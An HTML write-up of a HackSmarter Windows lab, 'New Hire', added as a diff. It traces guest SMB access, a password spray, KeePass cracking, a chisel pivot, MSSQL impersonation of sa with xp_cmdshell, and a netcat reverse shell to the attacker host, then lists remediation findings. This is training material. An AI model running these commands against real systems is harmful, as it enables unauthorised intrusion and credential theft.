@@ -1,0 +1,209 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>New Hire Case File — Manthan Bhatt</title>
+<meta name="description" content="HackSmarter New Hire: an onboarding password left on a guest share, a KeePass file on the IT share, and a SQL grant that runs commands as the admin user.">
+<meta property="og:title" content="HackSmarter: New Hire — Case File">
+<meta property="og:description" content="Guest SMB → default password spray → KeePass crack → WinRM → MSSQL impersonate sa → xp_cmdshell → password in a shortcut.">
+<meta property="og:image" content="https://portfolio.bhattmanthan.dev/writeups/new-hire/img/05-xp-cmdshell-reverse-shell.png">
+<link rel="icon" href="/favicon.svg">
+<script>
+  try {
+    var t = localStorage.getItem('theme');
+    if (t === 'dark' || (!t && matchMedia('(prefers-color-scheme: dark)').matches)) document.documentElement.classList.add('dark');
+  } catch (e) {}
+</script>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Serif:wght@400;600;700&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/writeups/casefile.css">
+</head>
+<body>
+<div class="wrap">
+
+<nav class="top">
+  <a href="/#writeups">← Case files</a>
+  <button id="theme" aria-label="Toggle dark mode">[LIGHT]</button>
+</nav>
+
+<header>
+  <div class="kicker">HackSmarter · Windows · Credential hygiene · MSSQL</div>
+  <h1>New Hire: the <em>onboarding kit</em> was the way in</h1>
+  <p class="lede">A standalone Windows server, no domain. HR's welcome email set the password, IT's share held the password database, and a forgotten SQL grant ran my commands as the admin user. The admin's own password was sitting in a desktop shortcut.</p>
+  <p class="facts"><span><a href="https://www.hacksmarter.org/courses/1b2c3202-4d4f-4d4d-98ec-f7dd9c873c52/take" target="_blank" rel="noopener noreferrer">HackSmarter ↗</a></span><span>Easy</span><span>Windows Server 2022 · standalone</span><span>Goal: sysadmin credentials</span></p>
+  <p class="dim" style="font-size:.85rem;margin-top:.75rem">Written with the help of AI from my own engagement notes. Passwords and the flag are redacted. <a href="https://medium.com/@antisocialstare/hacksmarter-new-hire-from-an-hr-share-to-the-sysadmin-password-f232f8fa9655" target="_blank" rel="noopener noreferrer">Read the story on Medium ↗</a></p>
+  <div class="path" aria-label="Attack path">
+    <span><b>guest</b><i>SMB</i><small>HR share readable without a login</small></span>
+    <span><b>tim.torner</b><i>default password</i><small>Never changed the onboarding password</small></span>
+    <span><b>fred.green</b><i>KeePass</i><small>Weak master password on the IT share</small></span>
+    <span><b>sa</b><i>IMPERSONATE</i><small>SQL grant, then xp_cmdshell</small></span>
+    <span class="end"><b>sysadmin</b><i>.lnk file</i><small>Password in a shortcut's arguments</small></span>
+  </div>
+</header>
+
+<div class="meter" aria-label="Progress through the attack chain">
+  <ol>
+    <li data-hop="1"><a href="#h1"><div class="bar"></div><div class="lab">guest</div></a></li>
+    <li data-hop="2"><a href="#h2"><div class="bar"></div><div class="lab">tim.torner</div></a></li>
+    <li data-hop="3"><a href="#h3"><div class="bar"></div><div class="lab">fred.green</div></a></li>
+    <li data-hop="4"><a href="#h4"><div class="bar"></div><div class="lab">sa</div></a></li>
+    <li data-hop="5"><a href="#h5"><div class="bar"></div><div class="lab">shell</div></a></li>
+    <li data-hop="6" class="last"><a href="#h6"><div class="bar"></div><div class="lab">sysadmin</div></a></li>
+  </ol>
+</div>
+
+<section id="recon">
+  <span class="eyebrow">First look</span>
+  <h2>No 88, no 389: not a domain</h2>
+  <p>Ping was blocked, so nmap called the host down until I added <code>-Pn</code>. Open: RPC (135), SMB (139/445), RDP (3389), WinRM (5985). No DNS, Kerberos or LDAP, which means a standalone machine. The whole AD toolkit (BloodHound, roasting, ADCS) is off the table. I lost time sketching a noPac attack before I noticed that.</p>
+  <div class="dead">
+    <span class="eyebrow">Missing ports are information</span>
+    <p>SQL Server was also running on 1433, but the firewall hid it from the outside. I only found it later from inside the box.</p>
+  </div>
+</section>
+
+<section id="chain">
+  <span class="eyebrow">The chain, hop by hop</span>
+  <h2>Six steps from a guest login</h2>
+
+  <div class="hop" id="h1" data-hop="1">
+    <div class="side"><div class="n">01</div><div class="via">Guest SMB</div><div class="gain"><small>Gained</small>names + default password</div></div>
+    <div>
+      <h3>HR's share explains how new accounts are set up</h3>
+      <div class="term"><div class="bar"><span>guest smb</span><button class="cp">copy</button></div><pre><span class="p">$</span> nxc smb $target -u '' -p '' --shares
+<span class="bad">STATUS_ACCESS_DENIED</span>
+<span class="p">$</span> nxc smb $target -u guest -p '' --shares
+<span class="hit">HR      READ</span>
+<span class="p">$</span> smbclient -U guest //$target/HR     <span class="c"># prompt OFF, mget *</span></pre></div>
+      <p>Three files mattered. <code>employees.eml</code> (Fred Green to HR) gave the temporary password every new hire gets, <span class="rd" title="Redacted">REDACTEDXX</span>, and said users must change it at first login. <code>New_Employees.pdf</code> listed four new starters, and <code>Recommendation.doc</code> added one more name. The email addresses showed the username format, <code>first.last</code>.</p>
+      <figure><img src="img/01-new-employees.png" alt="HR memo listing four new employees: Alvin Glein, Jen Daya, Tim Torner, Jose Castillo" loading="lazy"><figcaption>Fig. 1 · New_Employees.pdf from the HR share</figcaption></figure>
+    </div>
+  </div>
+
+  <div class="hop" id="h2" data-hop="2">
+    <div class="side"><div class="n">02</div><div class="via">Password spray</div><div class="gain"><small>Gained</small>tim.torner</div></div>
+    <div>
+      <h3>Two new hires never changed it</h3>
+      <div class="term"><div class="bar"><span>spray</span><button class="cp">copy</button></div><pre><span class="p">$</span> nxc smb $target -u usernames.txt -p '&lt;default_pass&gt;' --continue-on-success
+<span class="c">[+] WIN-0MTGMLVOBBO\lynda.smith:… (Guest)</span>
+<span class="bad">[-] WIN-0MTGMLVOBBO\fred.green:… STATUS_LOGON_FAILURE</span>
+<span class="c">[+] WIN-0MTGMLVOBBO\alvin.glein:… (Guest)
+[+] WIN-0MTGMLVOBBO\jen.daya:… (Guest)</span>
+<span class="hit">[+] WIN-0MTGMLVOBBO\tim.torner:…
+[+] WIN-0MTGMLVOBBO\jose.castillo:…</span>
+<span class="c">[+] WIN-0MTGMLVOBBO\shams.elmarakshi:… (Guest)</span></pre></div>
+      <div class="why"><b>Reading the output</b>A <code>(Guest)</code> result isn't a hit: the account doesn't exist and SMB fell back to guest. Only <code>tim.torner</code> and <code>jose.castillo</code> are real. Fred failing is useful too: he exists.</div>
+      <p><code>tim.torner</code> is a junior helpdesk user, and helpdesk can read the <code>IT</code> share. Jose couldn't.</p>
+      <figure><img src="img/02-it-share.png" alt="smbclient listing of the IT share: install guides, Database.kdb, PsExec64, putty" loading="lazy"><figcaption>Fig. 2 · the IT share, with Database.kdb in the middle</figcaption></figure>
+    </div>
+  </div>
+
+  <div class="hop" id="h3" data-hop="3">
+    <div class="side"><div class="n">03</div><div class="via">KeePass crack</div><div class="gain"><small>Gained</small>fred.green · WinRM</div></div>
+    <div>
+      <h3>A password database with a rockyou master password</h3>
+      <p><code>Database.kdb</code> is a KeePass 1.x file. The default password didn't open it, so I cracked the master password offline.</p>
+      <div class="term"><div class="bar"><span>keepass</span><button class="cp">copy</button></div><pre><span class="p">$</span> keepass2john IT_Share/Database.kdb &gt; hash.txt   <span class="c"># strip the "Database:" prefix for hashcat</span>
+<span class="p">$</span> hashcat -m 13400 hash.txt /usr/share/wordlists/rockyou.txt
+<span class="c">…:</span><span class="rd" title="Redacted">REDACTEDXX</span>
+<span class="p">$</span> evil-winrm -i $target -u fred.green -p '&lt;fred_pass&gt;'</pre></div>
+      <figure><img src="img/03-keepass-entries-redacted.png" alt="KeePass database with three entries: Fred Green, testaccount, legacyadmin; passwords redacted" loading="lazy"><figcaption>Fig. 3 · three entries, two of them decoys (passwords redacted)</figcaption></figure>
+      <p>Fred's entry was real; <code>testaccount</code> and <code>legacyadmin</code> were decoys. Fred has WinRM, and the user flag was on his desktop.</p>
+    </div>
+  </div>
+
+  <div class="hop" id="h4" data-hop="4">
+    <div class="side"><div class="n">04</div><div class="via">Pivot + MSSQL</div><div class="gain"><small>Gained</small>SQL as sa</div></div>
+    <div>
+      <h3>The service the outside scan never saw</h3>
+      <p>Fred is a plain user: Medium integrity, no useful privileges, no access to the admin profiles. A <code>C:\SQL2025</code> folder hinted at SQL Server, and <code>netstat</code> showed it listening on 1433.</p>
+      <figure><img src="img/04-netstat-1433.png" alt="netstat output with port 1433 listening highlighted" loading="lazy"><figcaption>Fig. 4 · 1433 listening locally</figcaption></figure>
+      <p>I forwarded it back to my machine with chisel. Evil-WinRM's <code>upload</code> wouldn't move the binary, so I served it over HTTP:</p>
+      <div class="term"><div class="bar"><span>chisel reverse forward</span><button class="cp">copy</button></div><pre><span class="c"># kali</span>
+<span class="p">$</span> python3 -m http.server 8000
+<span class="p">$</span> chisel server --reverse -p 8888
+<span class="c"># target, as fred</span>
+Invoke-WebRequest -Uri http://$LHOST:8000/chisel.exe -OutFile .\chisel.exe
+.\chisel.exe client $LHOST:8888 R:1433:127.0.0.1:1433</pre></div>
+      <div class="term"><div class="bar"><span>mssql</span><button class="cp">copy</button></div><pre><span class="p">$</span> impacket-mssqlclient 'fred.green:&lt;fred_pass&gt;'@127.0.0.1 -port 1433 -windows-auth
+<span class="c">SQL (WIN-0MTGMLVOBBO\fred.green  guest@master)&gt;</span> enum_impersonate
+<span class="c">execute as   database   permission_name   state_desc   grantee                      grantor</span>
+<span class="hit">b'LOGIN'     b''        IMPERSONATE       GRANT        WIN-0MTGMLVOBBO\fred.green   sa</span>
+<span class="c">SQL&gt;</span> exec_as_login sa
+<span class="c">SQL (sa dbo@master)&gt;</span> enable_xp_cmdshell
+<span class="c">SQL (sa dbo@master)&gt;</span> xp_cmdshell whoami
+<span class="bad">win-0mtgmlvobbo\sysadmin</span></pre></div>
+      <div class="dead">
+        <span class="eyebrow">Where I got stuck (Dec 8 to Dec 10)</span>
+        <p>I first landed as <code>guest@master</code> with only the default tables and wrote SQL Server off as a decoy. <a href="https://0xmr.qzz.io/posts/newhire/" target="_blank" rel="noopener noreferrer">0xmr's write-up</a> pointed me back at it. It stops before the reverse shell, so the next two steps were solo. Also: impacket defaults to SQL auth, so Fred's Windows account needs <code>-windows-auth</code>.</p>
+      </div>
+      <div class="why"><b>Why it worked</b>IMPERSONATE on <code>sa</code> makes Fred a SQL sysadmin, and <code>xp_cmdshell</code> runs OS commands as the SQL Server service account. On this box that account is the <code>sysadmin</code> user.</div>
+    </div>
+  </div>
+
+  <div class="hop" id="h5" data-hop="5">
+    <div class="side"><div class="n">05</div><div class="via">xp_cmdshell</div><div class="gain"><small>Gained</small>shell as sysadmin</div></div>
+    <div>
+      <h3>Five tries at a reverse shell</h3>
+      <ul class="find">
+        <li><span class="sev">Try 1</span><div><b>PowerShell TCP one-liner</b><span class="fix">SQL syntax error. Impacket already wraps the argument in single quotes, so mine closed it early. Use double quotes.</span></div></li>
+        <li><span class="sev">Try 2</span><div><b><code>nc.exe</code> in Fred's Documents</b><span class="fix">“Cannot find the file”: commands run as sysadmin, which can't read Fred's profile.</span></div></li>
+        <li><span class="sev">Try 3</span><div><b>Copied to <code>C:\Windows\Temp</code></b><span class="fix">Access denied: the copied file wasn't executable for sysadmin.</span></div></li>
+        <li><span class="sev">Try 4</span><div><b><code>C:\ProgramData</code>, <code>-e sh</code></b><span class="fix">Connects, then dies. There is no <code>sh</code> on Windows.</span></div></li>
+        <li><span class="sev crit">Try 5</span><div><b>Same file, <code>-e cmd.exe</code></b><span class="fix">Shell.</span></div></li>
+      </ul>
+      <div class="term"><div class="bar"><span>the one that worked</span><button class="cp">copy</button></div><pre>xp_cmdshell "cmd /c C:\ProgramData\nc.exe -e cmd.exe $LHOST 9001"</pre></div>
+      <figure><img src="img/05-xp-cmdshell-reverse-shell.png" alt="Left: netcat listener receiving a Windows cmd shell. Right: xp_cmdshell downloading nc64.exe and launching it" loading="lazy"><figcaption>Fig. 5 · listener on the left, xp_cmdshell on the right</figcaption></figure>
+    </div>
+  </div>
+
+  <div class="hop" id="h6" data-hop="6">
+    <div class="side"><div class="n">06</div><div class="via">Stored credentials</div><div class="gain end"><small>Gained</small>sysadmin password</div></div>
+    <div>
+      <h3>The password was in a shortcut</h3>
+      <p>The only file in sysadmin's profile was <code>Documents\ssh.lnk</code>. I copied it to <code>C:\ProgramData</code>, pulled it down through Fred's session and parsed it:</p>
+      <div class="term"><div class="bar"><span>lnkinfo</span><button class="cp">copy</button></div><pre><span class="p">$</span> lnkinfo ssh.lnk
+<span class="c">Local path: C:\Windows\System32\OpenSSH\ssh.exe</span>
+<span class="hit">Command line arguments: admin@10.0.0.1 -p </span><span class="rd" title="Redacted">REDACTEDXX</span>
+<span class="p">$</span> evil-winrm -i $target -u sysadmin -p '&lt;sysadmin_pass&gt;'</pre></div>
+      <p>Someone typed the password after <code>-p</code>, which for SSH is the <em>port</em> flag. It was also sysadmin's Windows password.</p>
+      <figure><img src="img/06-sysadmin-winrm-redacted.png" alt="evil-winrm session as sysadmin, password redacted" loading="lazy"><figcaption>Fig. 6 · WinRM as sysadmin (password redacted)</figcaption></figure>
+      <div class="why"><b>In hindsight</b>Once <code>xp_cmdshell</code> ran as sysadmin I didn't need a shell at all. <code>xp_cmdshell "copy …\ssh.lnk C:\ProgramData\"</code> would have fetched the file directly.</div>
+    </div>
+  </div>
+</section>
+
+<section id="findings">
+  <span class="eyebrow">Report view</span>
+  <h2>What to fix</h2>
+  <ul class="find">
+    <li><span class="sev crit">Critical</span><div><b>SQL login <code>fred.green</code> can impersonate <code>sa</code>; <code>xp_cmdshell</code> runs as an admin user</b><span class="fix">Revoke the grant, keep <code>xp_cmdshell</code> off, and run SQL Server as a low-privilege virtual service account.</span></div></li>
+    <li><span class="sev high">High</span><div><b>Default onboarding password never changed, and emailed on a guest-readable share</b><span class="fix">Unique one-time passwords, forced change at first logon, disable unused new-hire accounts, stop emailing passwords.</span></div></li>
+    <li><span class="sev high">High</span><div><b>KeePass database with a wordlist master password on the IT share</b><span class="fix">Take it off the share, use KeePass 2.x with a strong passphrase and key file, rotate everything inside.</span></div></li>
+    <li><span class="sev high">High</span><div><b>Admin password in plaintext in <code>ssh.lnk</code>, reused for <code>sysadmin</code></b><span class="fix">Delete the shortcut, rotate the password, use SSH keys, no reuse across systems.</span></div></li>
+    <li><span class="sev">Medium</span><div><b>Guest account enabled; HR share readable without authentication</b><span class="fix">Disable guest; restrict the HR share to HR.</span></div></li>
+    <li><span class="sev">Low</span><div><b>SMB signing not required</b><span class="fix">Require SMB signing by GPO.</span></div></li>
+  </ul>
+</section>
+
+<section id="lessons">
+  <span class="eyebrow">Next time</span>
+  <h2>Takeaways</h2>
+  <ul class="plain">
+    <li>Check which ports are <em>missing</em>. No 88 or 389 means a standalone host, so skip the AD playbook.</li>
+    <li>Re-run recon from inside every shell (<code>netstat -ano</code>) before hunting for exploits.</li>
+    <li>In any SQL Server, run <code>enum_impersonate</code>, <code>enum_links</code> and <code>enum_users</code> before calling it a dead end.</li>
+    <li>Windows reverse shells: <code>-e cmd.exe</code>, never <code>sh</code>; stage binaries in <code>C:\ProgramData</code> or <code>C:\Users\Public</code>.</li>
+    <li>Ask “do I even need a shell?” once I already have command execution.</li>
+  </ul>
+</section>
+
+<footer>
+  <span>Passwords and the flag redacted · Written with AI assistance · <a href="https://medium.com/@antisocialstare/hacksmarter-new-hire-from-an-hr-share-to-the-sysadmin-password-f232f8fa9655" target="_blank" rel="noopener noreferrer">Medium</a></span>
+  <a href="/#writeups">← Back to case files</a>
+</footer>
+
+</div>
+<script src="/writeups/casefile.js"></script>
+</body>
+</html>
